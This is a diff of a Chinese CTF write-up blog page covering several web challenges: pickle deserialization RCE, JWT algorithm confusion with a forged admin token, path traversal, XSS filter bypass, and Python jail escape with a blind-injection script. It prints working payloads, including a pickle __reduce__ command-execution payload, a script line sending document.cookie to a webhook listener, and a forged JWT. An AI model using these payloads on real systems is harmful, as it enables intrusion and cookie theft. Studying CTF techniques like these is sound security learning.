+<h4 id="payload："><a href="#payload：" class="headerlink" title="payload："></a>payload：</h4><div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> pickle, base64</span><br><span class="line"></span><br><span class="line">cmd = <span class="string">&quot;cat /proc/1/environ &quot;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">P</span>:</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__reduce__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="keyword">return</span> (<span class="built_in">eval</span>, (<span class="string">&quot;__import__(&#x27;os&#x27;).popen(%r).read()&quot;</span> % cmd,))</span><br><span class="line"></span><br><span class="line">payload = base64.b64encode(pickle.dumps(P(), protocol=<span class="number">0</span>)).decode()</span><br><span class="line"><span class="built_in">print</span>(payload)</span><br><span class="line"></span><br></pre></td></tr></table></figure></div>
 
 <h5 id="import-pickle-base64"><a href="#import-pickle-base64" class="headerlink" title="import pickle, base64"></a>import pickle, base64</h5><p>这里调用pickle，和base64的标准库；pickle用来给python序列化和反序列化的；base64用来进行编码的库</p>
-<p>:::danger<br>这里已知其对我们的输入会先进行base64解码，再python反序列化，因此这里我们对我们构造的payload先进行序列化，再base64编码与其对应。</p>
-<p>:::</p>
+<blockquote>
+<p><strong>警告</strong></p>
+<p>这里已知其对我们的输入会先进行base64解码，再python反序列化，因此这里我们对我们构造的payload先进行序列化，再base64编码与其对应。</p>
+</blockquote>
 <h5 id="cmd"><a href="#cmd" class="headerlink" title="cmd"></a>cmd</h5><p>这里面是我们要执行的系统命令</p>
 <h5 id="class"><a href="#class" class="headerlink" title="class"></a>class</h5><p>这里要定义一个类，因为我们要使用的魔术方法只能在写在类里面</p>
-<h5 id="reduce"><a href="#reduce" class="headerlink" title="reduce"></a><font style="color:#DF2A3F;"><strong>reduce</strong></font></h5><p>这是这题的关键，该魔术方法的作用是在定义pickle库反序列化时要进行的操作：</p>
+<h5 id="reduce"><a href="#reduce" class="headerlink" title="reduce"></a><strong>reduce</strong></h5><p>这是这题的关键，该魔术方法的作用是在定义pickle库反序列化时要进行的操作：</p>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">class</span> <span class="title class_">P</span>:</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__reduce__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="keyword">return</span> (<span class="built_in">eval</span>, (<span class="string">&quot;__import__(&#x27;os&#x27;).popen(%r).read()&quot;</span> % cmd,))</span><br></pre></td></tr></table></figure></div>
 
 <p>这里return(函数&#x2F;方法名，实际内容)</p>
@@ -951,22 +939,20 @@ require 'common.php';
 <h5 id="pickle-dumps-P-protocol-0"><a href="#pickle-dumps-P-protocol-0" class="headerlink" title="pickle.dumps(P(), protocol&#x3D;0))"></a>pickle.dumps(P(), protocol&#x3D;0))</h5><p>这里**P()**是实例化的类（注意__reduce__也是在实例化的类被反序列化才起作用）；<strong>protocol&#x3D;0</strong>这里是指定pickle的版本，这里选择0是方便看（0版为纯文本格式），这里甚至可以省略，其默认会调用最新版。</p>
 <h5 id="decode"><a href="#decode" class="headerlink" title=".decode()"></a>.decode()</h5><p>在这里也是<strong>可选</strong>.</p>
 <p>这里最后的**.decode()**是将二进制字节(bytes)按照UTF-8（转换规则）转换成字符串(str)，这里是python与php最大的区别，python这里即使已经使用了base64编码，但是其本质上依旧是二进制字节，需要调用方法来转换，而在php中其显示都是str</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795509020171-975f729e-d785-4636-995a-7278eba6c346.png"
-                      width="642" height="190" title="" crop="0,0,1,1" id="uf80c4ce2" class="ne-image"
-                >
-
+                     data-src="/images/myctf-37.png"
+                      alt="图37"
+                ></p>
 <p>这里的flag并没有放在根目录下,准确来说好像甚至没有给他创建存放的文件</p>
 <p>这里选择查看进程的环境变量&#x2F;proc&#x2F;1&#x2F;environ</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796135720669-211ac102-c101-48bb-b66a-7be90fdf7199.png"
-                      width="1034" title="" crop="0,0,1,1" id="u531e9763" class="ne-image"
-                >
-
+                     data-src="/images/myctf-38.png"
+                      alt="图38"
+                ></p>
 <p><strong>flag在最后一行。</strong></p>
 <h3 id="小区团长的后台"><a href="#小区团长的后台" class="headerlink" title="小区团长的后台"></a>小区团长的后台</h3><p><strong>考点</strong>：算法混淆</p>
 <p>核心原因就是对称签名密钥使用非对称签名公钥。</p>
@@ -975,21 +961,24 @@ require 'common.php';
 <p><a class="link"   target="_blank" rel="noopener" href="https://www.bilibili.com/video/BV14MtP6hEQ3/?spm_id_from=333.1387.favlist.content.click&vd_source=0b872fee3ff8d874f68633845fc236a4" >https://www.bilibili.com/video/BV14MtP6hEQ3/?spm_id_from&#x3D;333.1387.favlist.content.click&amp;vd_source&#x3D;0b872fee3ff8d874f68633845fc236a4<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
 <p><strong>漏洞原理：</strong></p>
-<p>:::color1<br>（说实话其实这里这种情况也只会在CTF的题目中出现了，这里完全是因为开发者的校验层代码写的有问题，更准确来说应该是故意的）这里在对身份凭证进行校验时，支持两种算法，一种是常见的RS256也就是非对称算法，还有一种就是HS256对称算法，对于RS256来说其也会用来签名，这里题目中刚好有用RS256来验证订单可信度，其给予了公钥，而这里登录后台支持HS256验证，对HS256来说其只有一把密钥，而在身份校验的JWT中可以标明校验算法，而如果一旦知道密钥就可以篡改JWT，这里服务端犯的就是过于信任客户端，和将RS256的公钥作为HS256私钥使用。</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>（说实话其实这里这种情况也只会在CTF的题目中出现了，这里完全是因为开发者的校验层代码写的有问题，更准确来说应该是故意的）这里在对身份凭证进行校验时，支持两种算法，一种是常见的RS256也就是非对称算法，还有一种就是HS256对称算法，对于RS256来说其也会用来签名，这里题目中刚好有用RS256来验证订单可信度，其给予了公钥，而这里登录后台支持HS256验证，对HS256来说其只有一把密钥，而在身份校验的JWT中可以标明校验算法，而如果一旦知道密钥就可以篡改JWT，这里服务端犯的就是过于信任客户端，和将RS256的公钥作为HS256私钥使用。</p>
+</blockquote>
 <p>流程就是现在其公钥获取处，获取到公钥，利用JWT工具将HEADR部分的算法部分改为HS256（对称加密）</p>
 <p>这里在<code>/.well-known/jwks.json</code>中以JWKS的格式公布了验证签名的公钥</p>
 <p>这里<strong>补充</strong>一下：JWKS是常用来公布密钥的一种形式，实际的公钥本体是PEM形式的，这里还需要一个转换过程，这里我使用的是我的自研工具：JWKS-&gt;PEM的工具，直接找在线工具也可以：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796692235464-b02f4dfb-1062-44bd-85d6-6eb84a927439.png"
-                      width="560" title="" crop="0,0,1,1" id="u6968ad2a" class="ne-image"
-                >
-
+                     data-src="/images/myctf-39.png"
+                      alt="图39"
+                ></p>
 <p>这里生成COOKIE的值：</p>
-<p>:::warning<br>eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6InhpYW5kYS1wYXktMjAyNiJ9.eyJzdWIiOiJ4aWFvbWluZyIsIm5hbWUiOiLlsI_mmI4iLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTY2OTIxMjgsImV4cCI6MTc5NjY5NTcyOH0.l5rxNjz3tO8IauAUToRNCSXc9-UKzUbL_9VT5xBe60c</p>
-<p>:::</p>
+<blockquote>
+<p><strong>注意</strong></p>
+<p>eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6InhpYW5kYS1wYXktMjAyNiJ9.eyJzdWIiOiJ4aWFvbWluZyIsIm5hbWUiOiLlsI_mmI4iLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTY2OTIxMjgsImV4cCI6MTc5NjY5NTcyOH0.l5rxNjz3tO8IauAUToRNCSXc9-UKzUbL_9VT5xBe60c</p>
+</blockquote>
 <p>这里将COOKIE的值保存在浏览器存储中，这样就可以直接点击访问管理台，</p>
 <p>发现里面有文件导出功能（可以采用这种方式：<code>/download.php?file=文件名</code>），且下面有提醒我们flag就在flag这个文件里面，这里我们尝试访问：</p>
 <p>直接访问&#x2F;flag显示路径不存在，这里很可能是在工作目录下，而flag大概率在根目录下，这里尝试目录穿越：</p>
@@ -997,142 +986,133 @@ require 'common.php';
 
 <p>其会处理一次..&#x2F;，因此这里要双写，这里在试探时要多试几次。</p>
 <h3 id="失物招领处"><a href="#失物招领处" class="headerlink" title="失物招领处"></a>失物招领处</h3><p>简单XSS</p>
-<p>这里尝试测试xss：<strong><script>alert(&quot;1&quot;)</script></strong></p>
-<img  
+<p>这里尝试测试xss：<code>&lt;script&gt;alert(&quot;1&quot;)&lt;/script&gt;</code></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795615313443-916edc88-e5a6-4d16-8399-c957169c7224.png"
-                      width="305" height="181" title="" crop="0,0,1,1" id="u70816139" class="ne-image"
-                >
-
-
-
-<img  
+                     data-src="/images/myctf-40.png"
+                      alt="图40"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795615330117-c604ecb6-e5ba-434b-90e5-33e00f4810b6.png"
-                      width="441" height="126" title="" crop="0,0,1,1" id="uef23e486" class="ne-image"
-                >
-
-<p>发现这里被识别了，根据残留推测其是利用正则匹配**&lt;script<strong>和</strong>&lt;&#x2F;script**部分</p>
+                     data-src="/images/myctf-41.png"
+                      alt="图41"
+                ></p>
+<p>发现这里被识别了，根据残留推测其是利用正则匹配 <code>&lt;script</code> 和 <code>&lt;/script</code> 部分</p>
 <p>这里尝试大小写绕过：</p>
-<p><strong><sCript>alert(&quot;1&quot;)</Script></strong>，发现成功获得弹窗</p>
-<img  
+<p><code>&lt;sCript&gt;alert(&quot;1&quot;)&lt;/Script&gt;</code>，发现成功获得弹窗</p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795615468174-e6b7a6a8-3df6-46cf-9fb9-dfa2f935f7cf.png"
-                      width="852" title="" crop="0,0,1,1" id="ud1d0a551" class="ne-image"
-                >
-
+                     data-src="/images/myctf-42.png"
+                      alt="图42"
+                ></p>
 <p>这里使用在线监听网站工具：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://webhook.site/" >https://webhook.site/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<p>然后构造：<strong><script>fetch(&#39;https://你的监听服务?thy=&#39;+document.cookie)</script></strong></p>
+<p>然后构造：<code>&lt;script&gt;fetch(&#39;https://你的监听服务?thy=&#39;+document.cookie)&lt;/script&gt;</code></p>
 <p>获取管理员Cookie</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795615589587-8177cad1-5c96-4dea-9c9e-be26253bb748.png"
-                      width="1208" title="" crop="0,0,1,1" id="u586a87dd" class="ne-image"
-                >
-
+                     data-src="/images/myctf-43.png"
+                      alt="图43"
+                ></p>
 <p><strong>flag在Cookie里面</strong></p>
 <h3 id="pyjail1-0"><a href="#pyjail1-0" class="headerlink" title="pyjail1.0"></a>pyjail1.0</h3><p>python的沙箱逃逸，这一题考察的是黑名单+长度限制的逃逸</p>
 <p><strong>题目讲解：</strong></p>
-<p><strong><font style="color:#DF2A3F;">解法1</font></strong></p>
+<p><strong>解法1</strong></p>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">black_list = [<span class="string">&#x27;$&#123;&#x27;</span>, <span class="string">&#x27;import&#x27;</span>, <span class="string">&#x27;os&#x27;</span>, <span class="string">&#x27;system&#x27;</span>, <span class="string">&#x27;popen&#x27;</span>, <span class="string">&#x27;join&#x27;</span>,</span><br><span class="line">              <span class="string">&#x27;context&#x27;</span>, <span class="string">&#x27;sys&#x27;</span>, <span class="string">&#x27;__&#x27;</span>, <span class="string">&#x27;builtins&#x27;</span>, <span class="string">&#x27;eval&#x27;</span>, <span class="string">&#x27;exec&#x27;</span>,<span class="string">&#x27;ord&#x27;</span>]</span><br><span class="line"><span class="comment">#黑名单过滤常见利用</span></span><br><span class="line"><span class="built_in">len</span>(payload) &gt; <span class="number">37</span></span><br><span class="line"><span class="comment">#输入payload字符数量限制</span></span><br></pre></td></tr></table></figure></div>
 
 <p>这里的绕过<strong>核心</strong>是，app这个可以跨请求的全局对象和可以打开文件的函数open还有条件语句if没有被黑名单禁止</p>
 <p><strong>payload利用链：</strong></p>
-<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">payload=app.thy=<span class="built_in">open</span>(<span class="string">&#x27;flag&#x27;</span>).read()</span><br><span class="line"><span class="comment">#利用全局对象app存储flag</span></span><br><span class="line"></span><br><span class="line">payload=<span class="number">1</span> <span class="keyword">if</span> <span class="built_in">len</span>(app.thy)==<span class="number">25</span> <span class="keyword">else</span> <span class="number">1</span>/<span class="number">0</span></span><br><span class="line"><span class="comment">#确定flag字符数量</span></span><br><span class="line"></span><br><span class="line">payload=<span class="number">1</span> <span class="keyword">if</span> app.thy[索引]==<span class="string">&#x27;爆破字符&#x27;</span> <span class="keyword">else</span> <span class="number">1</span>/<span class="number">0</span> </span><br><span class="line"><span class="comment">#爆破字符</span></span><br><span class="line"></span><br></pre></td></tr></table></figure></div>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">payload=app.thy=<span class="built_in">open</span>(<span class="string">&#x27;flag&#x27;</span>).read()</span><br><span class="line"><span class="comment">#利用全局对象app存储flag</span></span><br><span class="line"></span><br><span class="line">payload=<span class="number">1</span> <span class="keyword">if</span> <span class="built_in">len</span>(app.thy)==<span class="number">25</span> <span class="keyword">else</span> <span class="number">1</span>/<span class="number">0</span></span><br><span class="line"><span class="comment">#确定flag字符数量</span></span><br><span class="line"></span><br><span class="line">payload=<span class="number">1</span> <span class="keyword">if</span> app.thy[索引]==<span class="string">&#x27;爆破字符&#x27;</span> <span class="keyword">else</span> <span class="number">1</span>/<span class="number">0</span></span><br><span class="line"><span class="comment">#爆破字符</span></span><br><span class="line"></span><br></pre></td></tr></table></figure></div>
 
 <ul>
-<li>这里先在app上建立一个属性（直接<font style="background-color:#D8DAD9;"> </font><strong><font style="background-color:#D8DAD9;">.</font></strong><font style="background-color:#D8DAD9;"> + </font><strong><font style="background-color:#D8DAD9;">名字</font></strong> 就可以了）然后利用open结合read()读取flag目录（这里尝试读取flag目录，发现存在）并将内容存储到创建的属性中</li>
+<li>这里先在app上建立一个属性（直接 <strong>.</strong> + <strong>名字</strong> 就可以了）然后利用open结合read()读取flag目录（这里尝试读取flag目录，发现存在）并将内容存储到创建的属性中</li>
 </ul>
-<p><strong><font style="color:#74B602;">第一句直接利用hackbar在将flag读取进变量即可</font></strong></p>
+<p><strong>第一句直接利用hackbar在将flag读取进变量即可</strong></p>
 <ul>
 <li>利用len函数判断字符串数量，这里并且结合python中的条件表达式（…if…else…）这里在else后面设置一个0除的表达式（在python中0做除数会直接报错，利用这个思路进行爆破），这里优先爆破字符串数量</li>
 </ul>
-<p><strong><font style="color:#74B602;">BP爆破字符数量</font></strong></p>
-<img  
+<p><strong>BP爆破字符数量</strong></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795956097364-4f1d502a-dd6b-446d-9f39-73b0c5f056ac.png"
-                      width="1030" title="" crop="0,0,1,1" id="u67caca1c" class="ne-image"
-                >
-
+                     data-src="/images/myctf-44.png"
+                      alt="图44"
+                ></p>
 <ul>
 <li>在利用索引位按照上面思路爆破字符</li>
 </ul>
-<p><strong><font style="color:#74B602;">使用集束炸弹模式爆破</font></strong></p>
-<img  
+<p><strong>使用集束炸弹模式爆破</strong></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795956118977-9a731f58-7d4a-4464-a215-82db02babd70.png"
-                      width="540" title="" crop="0,0,1,1" id="u00bce0da" class="ne-image"
-                >
-
-<img  
+                     data-src="/images/myctf-45.png"
+                      alt="图45"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795956130529-781960f0-7e98-4841-a885-e69de13775b4.png"
-                      width="616" title="" crop="0,0,1,1" id="u7a74b657" class="ne-image"
-                >
-
+                     data-src="/images/myctf-46.png"
+                      alt="图46"
+                ></p>
 <p>这里出了个flag：<strong>MYCTF{pyj41l_br34k_0ut_1}</strong></p>
 <p>最后这里我怎么提交都提交不了，因此这里我确定这应该是诱饵flag，这里直接本身直接猜测文件名为flag就是可能有一定问题，根据<strong>动态容器flag注入原理</strong>我决定从<strong>环境变量</strong>入手。</p>
 <table>
 <thead>
 <tr>
-<th align="left"><strong><font style="color:rgba(0, 0, 0, 0.9);">顺序</font></strong></th>
-<th align="left"><strong><font style="color:rgba(0, 0, 0, 0.9);">payload</font></strong></th>
-<th align="left"><strong><font style="color:rgba(0, 0, 0, 0.9);">字段</font></strong></th>
+<th align="left"><strong>顺序</strong></th>
+<th align="left"><strong>payload</strong></th>
+<th align="left"><strong>字段</strong></th>
 </tr>
 </thead>
 <tbody><tr>
-<td align="left"><font style="color:rgba(0, 0, 0, 0.9);">1</font></td>
-<td align="left"><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;app.a=open(&quot;/proc/1/environ&quot;).&lt;/font&gt;**&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;read()&lt;/font&gt;**</code></td>
-<td align="left"><font style="color:rgba(0, 0, 0, 0.9);"></font></td>
+<td align="left">1</td>
+<td align="left"><code>app.a=open(&quot;/proc/1/environ&quot;).**read()**</code></td>
+<td align="left"></td>
 </tr>
 <tr>
-<td align="left"><font style="color:rgba(0, 0, 0, 0.9);">2</font></td>
-<td align="left"><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;app.c=app.a.find(request.form[&quot;c&quot;])&lt;/font&gt;</code></td>
-<td align="left"><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;c=FLAG=&lt;/font&gt;</code></td>
+<td align="left">2</td>
+<td align="left"><code>app.c=app.a.find(request.form[&quot;c&quot;])</code></td>
+<td align="left"><code>c=FLAG=</code></td>
 </tr>
 <tr>
-<td align="left"><font style="color:rgba(0, 0, 0, 0.9);">3</font></td>
-<td align="left"><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;app.a=app.a[app.c+5:]&lt;/font&gt;</code></td>
-<td align="left"><font style="color:rgba(0, 0, 0, 0.9);"></font></td>
+<td align="left">3</td>
+<td align="left"><code>app.a=app.a[app.c+5:]</code></td>
+<td align="left"></td>
 </tr>
 <tr>
-<td align="left"><font style="color:rgba(0, 0, 0, 0.9);">4</font></td>
-<td align="left"><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;1/(app.a[0]&gt;chr(79))&lt;/font&gt;</code></td>
-<td align="left"><font style="color:rgba(0, 0, 0, 0.9);"></font></td>
+<td align="left">4</td>
+<td align="left"><code>1/(app.a[0]&gt;chr(79))</code></td>
+<td align="left"></td>
 </tr>
 </tbody></table>
-<p><strong><font style="color:rgba(0, 0, 0, 0.9);">1.</font></strong><code>**&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;app.a=open(&quot;/proc/1/environ&quot;).read()&lt;/font&gt;**</code></p>
-<p><font style="color:rgba(0, 0, 0, 0.9);">这里还是利用全局存储将1进程的环境变量读取下来</font></p>
-<p><strong><font style="color:rgba(0, 0, 0, 0.9);">2.</font></strong><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;app.c=app.a.find(request.form[&quot;c&quot;])&amp;c=FLAG=&lt;/font&gt;</code></p>
-<p><font style="color:rgba(0, 0, 0, 0.9);">这里用来在环境变量众多配置中锁定flag（这里匹配键名），利用request.form接收POST表单的属性进行参数拼接，绕过字符串数量限制。</font></p>
-<p><strong><font style="color:rgba(0, 0, 0, 0.9);">3.</font></strong><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;app.a=app.a[app.c+5:]&lt;/font&gt;</code></p>
-<p><font style="color:rgba(0, 0, 0, 0.9);">字符串切割，这里将</font><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;FLAG=&lt;/font&gt;</code><font style="color:rgba(0, 0, 0, 0.9);">后面的部分切出来前面的就flag本地大大加快盲注效率。</font></p>
-<p><strong><font style="color:rgba(0, 0, 0, 0.9);">4.</font></strong><code>&lt;font style=&quot;color:rgba(0, 0, 0, 0.9);background-color:rgba(0, 0, 0, 0.05);&quot;&gt;1/(app.a[0]&gt;chr(79))&lt;/font&gt;</code></p>
+<p><strong>1.</strong><code>**app.a=open(&quot;/proc/1/environ&quot;).read()**</code></p>
+<p>这里还是利用全局存储将1进程的环境变量读取下来</p>
+<p><strong>2.</strong><code>app.c=app.a.find(request.form[&quot;c&quot;])&amp;c=FLAG=</code></p>
+<p>这里用来在环境变量众多配置中锁定flag（这里匹配键名），利用request.form接收POST表单的属性进行参数拼接，绕过字符串数量限制。</p>
+<p><strong>3.</strong><code>app.a=app.a[app.c+5:]</code></p>
+<p>字符串切割，这里将<code>FLAG=</code>后面的部分切出来前面的就flag本地大大加快盲注效率。</p>
+<p><strong>4.</strong><code>1/(app.a[0]&gt;chr(79))</code></p>
 <p>结合除零来进行盲注</p>
 <p>这里盲注的过程过于机械，这里让AI申写了一个脚本：</p>
-<details class="lake-collapse"><summary id="uaa1156b5"><span class="ne-text" style="font-size: 16px">盲注脚本（正在学习脚本之路）</span></summary><pre data-language="python" id="rmeM6" class="ne-codeblock language-python"><code>import urllib.parse, urllib.request, urllib.error,time
-
-<p>B &#x3D; &quot;<a class="link"   target="_blank" rel="noopener" href="http://80-3143c56a-7963-4c1a-a5a8-406466e9bcbc.challenge.ctfplus.cn/" >http://80-3143c56a-7963-4c1a-a5a8-406466e9bcbc.challenge.ctfplus.cn/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a>&quot;</p>
-<p>def send(p, **f):<br>    d &#x3D; {&quot;payload&quot;: p}<br>    d.update(f)<br>    r &#x3D; urllib.request.Request(B, data&#x3D;urllib.parse.urlencode(d).encode())<br>    try:<br>        with urllib.request.urlopen(r, timeout&#x3D;10) as x:    #防止直接穿透<br>            return x.status, x.read().decode()<br>    except urllib.error.HTTPError as e:<br>        return e.code, &quot;&quot;<br>    except Exception:<br>        return 0, &quot;&quot;          # 超时、断连统一当 0，交给上层重试</p>
-<p>def yes(p, **f):<br>    for _ in range(6):<br>        code, body &#x3D; send(p, **f)<br>        if code &#x3D;&#x3D; 200 and body.strip() &#x3D;&#x3D; &quot;success!&quot;:<br>            return True<br>        if code &#x3D;&#x3D; 500:<br>            return False<br>        time.sleep(0.3)       # 0 或 5xx，歇一下再来<br>    raise SystemExit(&quot;同一问失败 6 次: &quot; + p)</p>
+<blockquote>
+<p><strong>盲注脚本（正在学习脚本之路）</strong></p>
+<p>import urllib.parse, urllib.request, urllib.error,time<br>B &#x3D; &quot;<a class="link"   target="_blank" rel="noopener" href="http://80-3143c56a-7963-4c1a-a5a8-406466e9bcbc.challenge.ctfplus.cn/" >http://80-3143c56a-7963-4c1a-a5a8-406466e9bcbc.challenge.ctfplus.cn/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a>&quot;<br>def send(p, **f):<br>d &#x3D; {&quot;payload&quot;: p}<br>d.update(f)<br>r &#x3D; urllib.request.Request(B, data&#x3D;urllib.parse.urlencode(d).encode())<br>try:<br>with urllib.request.urlopen(r, timeout&#x3D;10) as x:    #防止直接穿透<br>return x.status, x.read().decode()<br>except urllib.error.HTTPError as e:<br>return e.code, &quot;&quot;<br>except Exception:<br>return 0, &quot;&quot;          # 超时、断连统一当 0，交给上层重试<br>def yes(p, **f):<br>for _ in range(6):<br>code, body &#x3D; send(p, **f)<br>if code &#x3D;&#x3D; 200 and body.strip() &#x3D;&#x3D; &quot;success!&quot;:<br>return True<br>if code &#x3D;&#x3D; 500:<br>return False<br>time.sleep(0.3)       # 0 或 5xx，歇一下再来<br>raise SystemExit(&quot;同一问失败 6 次: &quot; + p)</p>
 <h1 id="三步准备"><a href="#三步准备" class="headerlink" title="三步准备"></a>三步准备</h1><p>yes(‘app.a&#x3D;open(&quot;&#x2F;proc&#x2F;1&#x2F;environ&quot;).read()’)<br>yes(‘app.c&#x3D;app.a.find(request.form[&quot;c&quot;])’, c&#x3D;&quot;MYCTF{&quot;)<br>yes(&quot;app.a&#x3D;app.a[app.c:]&quot;)                                  #send 和 yes出问题了</p>
-<h1 id="主体"><a href="#主体" class="headerlink" title="主体"></a>主体</h1><p>flag &#x3D; &quot;&quot;<br>while not flag.endswith(&quot;}&quot;):<br>    i, lo, hi &#x3D; len(flag), 31, 127<br>    while lo + 1 &lt; hi:<br>        m &#x3D; (lo + hi) &#x2F;&#x2F; 2<br>        if yes(f&quot;1&#x2F;(app.a[{i}]&gt;chr({m}))&quot;):<br>            lo &#x3D; m<br>        else:<br>            hi &#x3D; m<br>    flag +&#x3D; chr(hi)<br>    print(flag)</code></pre></details><br><img  
+<h1 id="主体"><a href="#主体" class="headerlink" title="主体"></a>主体</h1><p>flag &#x3D; &quot;&quot;<br>while not flag.endswith(&quot;}&quot;):<br>i, lo, hi &#x3D; len(flag), 31, 127<br>while lo + 1 &lt; hi:<br>m &#x3D; (lo + hi) &#x2F;&#x2F; 2<br>if yes(f&quot;1&#x2F;(app.a[{i}]&gt;chr({m}))&quot;):<br>lo &#x3D; m<br>else:<br>hi &#x3D; m<br>flag +&#x3D; chr(hi)<br>print(flag)</p>
+</blockquote>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796212720742-3bde1da7-2a90-4c3e-b1eb-c8862b12a927.png"
-                      width="273" height="185" title="" crop="0,0,1,1" id="u8321e622" class="ne-image"
+                     data-src="/images/myctf-47.png"
+                      alt="图47"
                 ></p>
-<p><strong><font style="color:#DF2A3F;">解法二：</font></strong></p>
+<p><strong>解法二：</strong></p>
 <p>这里还有一种回显的做法：</p>
 <p><strong>注册钩子函数——响应劫持</strong></p>
 <blockquote>
@@ -1140,43 +1120,51 @@ require 'common.php';
 </blockquote>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">app.a=<span class="built_in">open</span>(request.form[<span class="string">&quot;z&quot;</span>]).read()   <span class="comment"># 36  读文件（路径走私）</span></span><br><span class="line">app.b=app.response_class               <span class="comment"># 24  把 Response 构造器缓存起来</span></span><br><span class="line">app.c=<span class="keyword">lambda</span> r:app.b(app.a)            <span class="comment"># 27  钩子函数</span></span><br><span class="line">app.d=app.after_request_funcs          <span class="comment"># 29  拿到钩子字典</span></span><br><span class="line">app.d[<span class="literal">None</span>]=[app.c]                    <span class="comment"># 19  注册</span></span><br></pre></td></tr></table></figure></div>
 
-<p>:::info<br>app.a&#x3D;open(request.form[“z”]).read()</p>
-<p>:::</p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p>app.a&#x3D;open(request.form[“z”]).read()</p>
+</blockquote>
 <p>首先利用参数拼接将想读出来的内容存储到app中</p>
-<p>:::info<br>app.b&#x3D;app.response_class </p>
